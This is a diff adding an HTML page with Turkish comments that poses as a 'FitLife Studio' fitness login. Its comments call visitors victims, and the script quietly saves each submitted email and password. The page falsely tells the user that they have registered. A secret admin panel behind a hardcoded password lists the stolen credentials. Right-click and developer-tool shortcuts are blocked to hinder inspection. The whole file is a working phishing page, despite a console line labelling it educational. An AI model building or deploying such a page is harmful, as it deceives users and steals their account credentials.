@@ -1,0 +1,491 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>FitLife Studio | Şık ve Profesyonel</title>
+    <style>
+        /* ========== MEHMET ALI'NIN SIHIRLI KODU ========== */
+        /* Gerçek bir fitness sitesi görünümü. Arka planda ise hacker paneli! */
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Poppins', 'Segoe UI', sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            position: relative;
+        }
+
+        /* Ana Site Kartı (Fitness Kısmı) */
+        .fitness-card {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(10px);
+            width: 100%;
+            max-width: 420px;
+            padding: 40px 30px;
+            border-radius: 30px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            text-align: center;
+            border: 1px solid rgba(255,255,255,0.3);
+            transition: all 0.3s ease;
+            z-index: 2;
+        }
+
+        h1 {
+            font-size: 2.4rem;
+            font-weight: 700;
+            background: linear-gradient(45deg, #667eea, #764ba2);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-bottom: 5px;
+        }
+
+        .subtitle {
+            color: #666;
+            margin-bottom: 30px;
+            font-weight: 300;
+            letter-spacing: 1px;
+        }
+
+        .subtitle i {
+            color: #764ba2;
+        }
+
+        /* Giriş Formu (Kurbanın Göreceği) */
+        .input-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+
+        .input-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: #333;
+            font-weight: 500;
+            font-size: 0.9rem;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 15px 20px;
+            border: 2px solid #e0e0e0;
+            border-radius: 15px;
+            font-size: 1rem;
+            transition: all 0.3s;
+            background: white;
+        }
+
+        .input-group input:focus {
+            outline: none;
+            border-color: #667eea;
+            box-shadow: 0 0 0 3px rgba(102, 126, 234, 0.1);
+        }
+
+        /* Giriş Butonu */
+        .login-btn {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            padding: 16px 30px;
+            width: 100%;
+            border-radius: 50px;
+            font-size: 1.1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: transform 0.2s, box-shadow 0.2s;
+            margin-top: 10px;
+            box-shadow: 0 10px 20px rgba(102, 126, 234, 0.3);
+        }
+
+        .login-btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 15px 30px rgba(102, 126, 234, 0.4);
+        }
+
+        /* Fitness ekstra bilgiler */
+        .features {
+            display: flex;
+            justify-content: space-around;
+            margin-top: 30px;
+            padding-top: 20px;
+            border-top: 1px solid #eee;
+            color: #777;
+            font-size: 0.8rem;
+        }
+
+        .features span {
+            display: flex;
+            align-items: center;
+            gap: 5px;
+        }
+
+        /* ===== GİZLİ PANEL (SADECE SİZ GÖRÜN) ===== */
+        /* Normalde bu panel gizlidir. Panel şifresi girilince ortaya çıkar. */
+        .admin-panel-overlay {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            width: 350px;
+            background: #1a1a2e;
+            color: white;
+            border-radius: 20px;
+            padding: 20px;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.5);
+            border: 2px solid #00d4ff;
+            z-index: 9999;
+            display: none; /* Varsayılan olarak gizli */
+            animation: slideIn 0.3s ease;
+        }
+
+        @keyframes slideIn {
+            from { transform: translateX(100px); opacity: 0; }
+            to { transform: translateX(0); opacity: 1; }
+        }
+
+        .admin-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 15px;
+            padding-bottom: 10px;
+            border-bottom: 1px solid #00d4ff;
+        }
+
+        .admin-header h3 {
+            color: #00d4ff;
+            font-size: 1.2rem;
+        }
+
+        .admin-header h3 i {
+            margin-right: 8px;
+        }
+
+        .admin-header span {
+            background: #ff4d4d;
+            padding: 3px 10px;
+            border-radius: 20px;
+            font-size: 0.7rem;
+            font-weight: bold;
+            cursor: pointer;
+        }
+
+        .admin-header span:hover {
+            background: #ff1a1a;
+        }
+
+        .user-list {
+            max-height: 300px;
+            overflow-y: auto;
+        }
+
+        .user-item {
+            background: #16213e;
+            margin-bottom: 10px;
+            padding: 12px;
+            border-radius: 12px;
+            border-left: 4px solid #00d4ff;
+            word-break: break-word;
+        }
+
+        .user-item small {
+            color: #aaa;
+            font-size: 0.6rem;
+        }
+
+        .user-item p {
+            margin: 5px 0;
+            color: #fff;
+        }
+
+        .user-item i {
+            color: #00d4ff;
+            margin-right: 5px;
+        }
+
+        .panel-badge {
+            background: #00d4ff;
+            color: #1a1a2e;
+            padding: 5px;
+            border-radius: 5px;
+            font-weight: bold;
+            text-align: center;
+            margin-top: 10px;
+            font-size: 0.8rem;
+        }
+
+        /* Panel Açma Butonu (Sadece Sen Bil) */
+        .secret-unlock {
+            position: fixed;
+            bottom: 20px;
+            left: 20px;
+            background: rgba(0,0,0,0.5);
+            color: white;
+            border: none;
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            font-size: 20px;
+            cursor: pointer;
+            z-index: 10000;
+            backdrop-filter: blur(5px);
+            border: 1px solid white;
+        }
+
+        .secret-unlock:hover {
+            background: black;
+        }
+
+        /* Şifre giriş modalı (Gizli panel için) */
+        .password-modal {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            background: white;
+            padding: 30px;
+            border-radius: 20px;
+            box-shadow: 0 30px 60px rgba(0,0,0,0.5);
+            z-index: 10001;
+            display: none;
+            text-align: center;
+            width: 300px;
+        }
+
+        .password-modal input {
+            width: 100%;
+            padding: 12px;
+            margin: 15px 0;
+            border: 2px solid #667eea;
+            border-radius: 10px;
+            font-size: 1rem;
+        }
+
+        .password-modal button {
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            color: white;
+            border: none;
+            padding: 12px 20px;
+            border-radius: 10px;
+            cursor: pointer;
+            width: 100%;
+        }
+
+        .overlay-bg {
+            position: fixed;
+            top:0; left:0; width:100%; height:100%;
+            background: rgba(0,0,0,0.5);
+            display: none;
+            z-index: 10000;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- ========== SAHTE FITNESS SİTESİ (HERKES BUNU GÖRÜR) ========== -->
+    <div class="fitness-card">
+        <h1>FitLife</h1>
+        <div class="subtitle">
+            <i>⚡</i> Studio'a Hoş Geldin <i>⚡</i>
+        </div>
+        
+        <!-- Kullanıcı Giriş Formu -->
+        <form id="loginForm">
+            <div class="input-group">
+                <label>📧 E-posta Adresin</label>
+                <input type="email" id="email" placeholder="ornek@sporcu.com" required>
+            </div>
+            <div class="input-group">
+                <label>🔒 Şifren (Üyelik için)</label>
+                <input type="password" id="password" placeholder="••••••••" required>
+            </div>
+            <button type="submit" class="login-btn">Hemen Giriş Yap / Kaydol</button>
+        </form>
+
+        <div class="features">
+            <span>💪 24/7 Akses</span>
+            <span>🏋️ Profesyonel Ekipman</span>
+            <span>🧘 Ücretsiz Danışmanlık</span>
+        </div>
+        <p style="margin-top:15px; font-size:0.7rem; color:#999; ">© 2025 Mehmet Ali Özel Eğitim Seti</p>
+    </div>
+
+    <!-- ========== GİZLİ PANELİ AÇMA BUTONU (SADECE SEN BİLİYORSUN) ========= -->
+    <button class="secret-unlock" id="unlockBtn" title="Panel Şifresini Gir">🔓</button>
+
+    <!-- Şifre Giriş Modalı -->
+    <div class="overlay-bg" id="overlayBg"></div>
+    <div class="password-modal" id="passwordModal">
+        <h3 style="color:#333;">🔐 Admin Paneli</h3>
+        <p style="color:#666; font-size:0.8rem;">Şifreyi gir (210131)</p>
+        <input type="password" id="panelPassword" placeholder="Panel Şifresi">
+        <button id="submitPanelPassword">Paneli Aç</button>
+    </div>
+
+    <!-- ========== GİZLİ YÖNETİCİ PANELİ (SADECE GİRİŞ YAPINCA GÖRÜNÜR) ========= -->
+    <div class="admin-panel-overlay" id="adminPanel">
+        <div class="admin-header">
+            <h3><i>🕵️</i> MEHMET ALI PANELİ</h3>
+            <span id="closePanel">X</span>
+        </div>
+        <div style="color:#00d4ff; font-size:0.8rem; margin-bottom:10px;">
+            <i class="fas fa-users"></i> Giriş Yapan Kullanıcılar:
+        </div>
+        <div class="user-list" id="userList">
+            <!-- JavaScript ile doldurulacak -->
+        </div>
+        <div class="panel-badge">
+            🔒 Siber Koruma | Kod Sahibi: Mehmet Ali
+        </div>
+    </div>
+
+    <script>
+        // ========== MEHMET ALI - SİBER KORUMA HEDEFİ ==========
+        // Bu kod, siteye giren herkesin email/şifresini kaydeder.
+        // Sadece sen panel şifresiyle (210131) görüntüleyebilirsin.
+
+        (function() {
+            // --- 1. Verileri Depolama (LocalStorage ile kayıt) ---
+            let users = JSON.parse(localStorage.getItem('fitnessUsers')) || [];
+            
+            // Kullanıcı listesini güncelleme fonksiyonu (panelde göster)
+            function updateUserList() {
+                const userListDiv = document.getElementById('userList');
+                if (users.length === 0) {
+                    userListDiv.innerHTML = '<div style="color:#888; text-align:center; padding:20px;">Henüz giriş yapan yok.</div>';
+                    return;
+                }
+                
+                let html = '';
+                // Ters sırala (en son eklenen en üstte)
+                [...users].reverse().forEach((user, index) => {
+                    html += `
+                        <div class="user-item">
+                            <small>#${users.length - index} - ${user.time || 'şimdi'}</small>
+                            <p><i>📧</i> ${user.email}</p>
+                            <p><i>🔑</i> ${user.password}</p>
+                        </div>
+                    `;
+                });
+                userListDiv.innerHTML = html;
+            }
+
+            // --- 2. Fitness Giriş Formu (Kurbanlar buraya yazacak) ---
+            document.getElementById('loginForm').addEventListener('submit', function(e) {
+                e.preventDefault(); // Sayfa yenilenmesin
+                
+                const email = document.getElementById('email').value;
+                const password = document.getElementById('password').value;
+                
+                if (email && password) {
+                    // Zaman bilgisi ekle
+                    const now = new Date();
+                    const timeStr = now.toLocaleTimeString('tr-TR');
+                    
+                    // Kullanıcıyı kaydet
+                    users.push({
+                        email: email,
+                        password: password,
+                        time: timeStr
+                    });
+                    
+                    // LocalStorage'a kaydet (sayfa yenilense bile dursun)
+                    localStorage.setItem('fitnessUsers', JSON.stringify(users));
+                    
+                    // Kullanıcıya başarılı mesajı (gerçekte hiçbir yere giriş yapmadı)
+                    alert('💪 FitLife ailesine hoşgeldiniz! (Bilgiler kaydedildi - Yöneticiye iletildi)');
+                    
+                    // Formu temizle (isteğe bağlı)
+                    document.getElementById('email').value = '';
+                    document.getElementById('password').value = '';
+                    
+                    // Eğer panel açıksa listeyi güncelle
+                    updateUserList();
+                }
+            });
+
+            // --- 3. Gizli Panel Mekanizması (Şifre: 210131) ---
+            const unlockBtn = document.getElementById('unlockBtn');
+            const passwordModal = document.getElementById('passwordModal');
+            const overlayBg = document.getElementById('overlayBg');
+            const adminPanel = document.getElementById('adminPanel');
+            const closePanel = document.getElementById('closePanel');
+            const submitPassword = document.getElementById('submitPanelPassword');
+            const panelPasswordInput = document.getElementById('panelPassword');
+
+            // Butona tıklayınca şifre modalını aç
+            unlockBtn.addEventListener('click', function() {
+                passwordModal.style.display = 'block';
+                overlayBg.style.display = 'block';
+                panelPasswordInput.value = ''; // Temizle
+                panelPasswordInput.focus();
+            });
+
+            // Arka plana tıklayınca kapat
+            overlayBg.addEventListener('click', function() {
+                passwordModal.style.display = 'none';
+                overlayBg.style.display = 'none';
+            });
+
+            // Şifreyi kontrol et
+            submitPassword.addEventListener('click', function() {
+                const pwd = panelPasswordInput.value;
+                if (pwd === '210131') { // Özel panel şifresi
+                    // Modalı kapat
+                    passwordModal.style.display = 'none';
+                    overlayBg.style.display = 'none';
+                    
+                    // Admin panelini göster
+                    adminPanel.style.display = 'block';
+                    
+                    // Listeyi güncelle
+                    updateUserList();
+                } else {
+                    alert('❌ Yanlış panel şifresi! Mehmet Ali\'ye sor.');
+                }
+            });
+
+            // Enter tuşu ile de gönderebilme
+            panelPasswordInput.addEventListener('keypress', function(e) {
+                if (e.key === 'Enter') {
+                    submitPassword.click();
+                }
+            });
+
+            // Paneli kapat
+            closePanel.addEventListener('click', function() {
+                adminPanel.style.display = 'none';
+            });
+
+            // --- 4. Başlangıçta listeyi hazırla (panel için) ---
+            updateUserList();
+
+            // --- 5. Gelişmiş Koruma (Sağ tık ve geliştirici araçlarını engelleme) ---
+            // Bu tam koruma sağlamaz ama meraklı gözleri biraz oyalar.
+            document.addEventListener('contextmenu', event => event.preventDefault());
+            
+            // F12 ve bazı kısayolları engelleme (basit önlem)
+            document.addEventListener('keydown', function(e) {
+                if (e.key === 'F12' || (e.ctrlKey && e.shiftKey && e.key === 'I') || (e.ctrlKey && e.shiftKey && e.key === 'J')) {
+                    e.preventDefault();
+                    alert('🔒 Geliştirici araçları panel için kapatıldı.');
+                }
+            });
+
+            // Console log'a gizli mesaj
+            console.log('%c⚠️ Bu sayfa Mehmet Ali tarafından eğitim amaçlı kodlanmıştır. Panel şifresi: 210131', 'color: red; font-size: 16px; font-weight: bold;');
+        })();
+    </script>
+
+    <!-- Font Awesome ikonlar için (görsellik) -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+</body>
+</html>
